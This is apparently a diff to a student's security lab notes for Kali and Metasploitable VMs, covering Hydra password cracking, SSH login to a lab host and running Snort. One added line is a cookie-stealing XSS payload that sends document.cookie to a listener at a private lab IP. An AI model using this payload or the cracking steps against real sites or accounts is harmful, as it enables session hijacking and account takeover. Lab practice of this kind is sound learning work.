@@ -1,4 +1,7 @@
 
+5. <script> new Image().src="http://192.168.45.136:8080/?cookie="+document.cookie;</script>
+
+
 6.Hydra Password Cracking
 
 Start VMs
@@ -11,8 +14,7 @@ Commands (Kali)
 
 locate unix_passwords.txt
 
-vi /opt/metasploit-framework/embedded/framework/data/wordlists/unix_passwords.txt
-
+echo "msfadmin" | sudo tee -a (paste path)
 Add:
 
 msfadmin
@@ -38,7 +40,7 @@ get TWiki20030201.tar.gz
 
 SSH Login
 
-ssh -o HostKeyAlgorithms=+ssh-rsa,ssh-dss msfadmin@192.168.62.129
+ssh -o HostKeyAlgorithms=+ssh-rsa msfadmin@192.168.62.129
 
 ---
 
@@ -146,7 +148,7 @@ sudo snort -T -c /etc/snort/snort.conf
 
 Run Snort
 
-sudo snort -A console -c /etc/snort/snort.conf
+sudo snort -A console -c /etc/snort/snort.conf -i ens33
 
 ---
 
